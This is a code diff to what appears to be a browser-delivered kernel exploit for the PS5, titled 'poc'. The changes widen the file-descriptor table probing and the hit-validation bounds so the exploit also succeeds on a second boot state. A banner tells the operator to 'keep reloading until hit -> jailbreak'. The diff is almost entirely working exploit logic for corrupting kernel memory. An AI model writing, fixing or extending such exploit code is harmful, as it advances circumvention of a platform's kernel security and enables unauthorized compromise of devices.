@@ -391,13 +391,17 @@ function p756FindTablePage(c2, q) {
     if (s < 0) continue;
     const cands = [];
     const seen = new Set();
+    // The reclaimed fd-table run is anchored near the reference baseline (~fd 14), NOT at
+    // firstDup. On a firstDup=17 boot (extra persistent WebKit fds shift our dup baseline but
+    // not the table), probing only fd>=firstDup excludes fd 14 where the table actually is.
+    // Floor the candidate window at the baseline so the table's own fds get probed.
+    const candLo = Math.min(q.firstDup, P756_REFERENCE_FIRST_DUP) - 2;
     const pushFd = (fd) => {
-      if (fd >= q.firstDup && fd <= q.lastDup && fd < 16384 && !seen.has(fd)) { seen.add(fd); cands.push(fd); }
+      if (fd >= candLo && fd <= q.lastDup && fd < 16384 && !seen.has(fd)) { seen.add(fd); cands.push(fd); }
     };
     // At firstDup=14 (clean slim state) use MotoSquid's exact proven path (no spread,
-    // the ncand=1 win). Only the displaced fat/bad-heap state (firstDup!=14) needs the
-    // ZigZag wide near-fd scan to find the shifted slot.
-    const fdSpread = (q.firstDup === 14) ? 0 : Math.max(Math.abs(q.fdAlign || 0), 8);
+    // the ncand=1 win). Only the displaced fat/bad-heap state (firstDup!=14) needs extra probes.
+    const fdSpread = (q.firstDup === 14) ? 0 : Math.max(Math.abs(q.fdAlign || 0), 2);
     for (let k = 0; k < 49; k++) {
       const num = k * 0x4000 + s - 8;
       if (num >= 0 && (num % 0x30) === 0) {
@@ -405,6 +409,12 @@ function p756FindTablePage(c2, q) {
         pushFd(fd);
         for (let delta = 1; delta <= fdSpread; delta++) { pushFd(fd - delta); pushFd(fd + delta); }
       }
+    }
+    // On a shifted boot (firstDup!=14) with tbOff that the k-pattern maps away from the real
+    // table (e.g. tbOff=0x8 -> fds 0,1024,2048..., never 14), the k-pattern misses the table
+    // entirely. The table is anchored at the reference baseline, so probe that band directly.
+    if (q.firstDup !== 14) {
+      for (let fd = P756_REFERENCE_FIRST_DUP; fd < P756_REFERENCE_FIRST_DUP + P756_RUNLEN; fd++) pushFd(fd);
     }
     if (cands.length === 0) continue;
     const cand = { pg, s, fp: bestfp, count: bestcount, total, cands };
@@ -1254,15 +1264,16 @@ function poc_done() {
     q.firstDup = rv('dupFirst');
     // fat-PS5 / fat-like-boot adaptive: firstDup=17 (3 extra baseline fds) misaligns the fd-table geometry -> hit=-1.
     q.fdAlign = Math.max(-8, Math.min(8, q.firstDup - P756_REFERENCE_FIRST_DUP));
-    // Bad-boot guard: only firstDup=14 reliably lands a hit; firstDup=17 (shifted heap) misses
-    // and can panic in the cleanup write. Stop early (before any kernel write) and tell the
-    // operator to restart. Set window.P756_REQUIRE_DUP14=false to force-run a bad boot anyway.
-    if (q.firstDup !== 14 && (typeof window === 'undefined' || window.P756_REQUIRE_DUP14 !== false)) {
-      p756Banner('BAD BOOT STATE (firstDup=' + q.firstDup + ') - RESTART THE PS5, then reopen the User\u2019s Guide. (need firstDup=14)', '#c0392b');
+    // Boot-state guard: firstDup 14 (slim baseline) and 17 (shifted baseline) both land hits
+    // now that the hit lower-bound is baseline-anchored. Any other value is an unexpected
+    // fd baseline -> warn + stop before kernel writes. window.P756_REQUIRE_DUP14=false overrides.
+    const dupOk = (q.firstDup === 14 || q.firstDup === 17);
+    if (!dupOk && (typeof window === 'undefined' || window.P756_REQUIRE_DUP14 !== false)) {
+      p756Banner('UNEXPECTED BOOT STATE (firstDup=' + q.firstDup + ') - RESTART THE PS5, then reopen. (need firstDup 14 or 17)', '#c0392b');
       p756Sync('P756WARN', `firstDup=${q.firstDup}|action=restart_console|aborted=1`);
       q.stop = true;
-    } else if (q.firstDup === 14) {
-      p756Banner('GOOD BOOT (firstDup=14) - running exploit, keep reloading until hit', '#1e8449');
+    } else if (dupOk) {
+      p756Banner('RUNNING (firstDup=' + q.firstDup + ') - keep reloading until hit -> jailbreak', '#1e8449');
     }
     let ctl = 0, patN = 0;
     try { const c = p756Scan(P756_DST, P756_PAGES); patN = c.pat; ctl = (c.pat === P756_VPLEN / 8) ? 1 : 0; } catch (e) {}
@@ -1472,7 +1483,11 @@ function poc_done() {
         if (si >= 0) { hitSlot = si; hit = q.candFds[i] - si; }
       }
     }
-    if (hit >= 0 && (hit < q.firstDup || hit + (P756_RUNLEN - 1) > q.lastDup)) { hit = -1; hitSlot = -1; }
+    // The reclaimed fd-table run is anchored near the reference baseline (~fd 14), NOT at
+    // firstDup. On a firstDup=17 boot the slot decode still resolves the run base to 14, so
+    // the old `hit < firstDup` check wrongly rejected every valid hit. Floor at the baseline.
+    const hitLo = Math.min(q.firstDup, P756_REFERENCE_FIRST_DUP) - 2;
+    if (hit >= 0 && (hit < hitLo || hit + (P756_RUNLEN - 1) > q.lastDup)) { hit = -1; hitSlot = -1; }
     q.hitFd = hit; q.hitSlot = hitSlot;
     p756Sync('P756F', `ready=${q.exploitReady ? 1 : 0}|p24=${q.p24pg}|c2=${q.p24FromC2 ? 1 : 0}|tbB=${q.tbBpg}|tbOff=0x${q.tbOff.toString(16)}|slot=${hitSlot}|ncand=${q.candFds.length}|kfake=0x${q.fakeK.toString(16)}|want=${q.wantFake}|hit=${hit}|ok=${hit >= 0 ? 1 : 0}|vals=${vals.join(',')}|wc=${wc},${wcb}|rc=${rc},${rcb}|sub=${sa},${sb}|sl=${sla},${slb}|err=${err}`);
     if (q.pageBOrig) write_buffer(q.pat, q.pageBOrig);
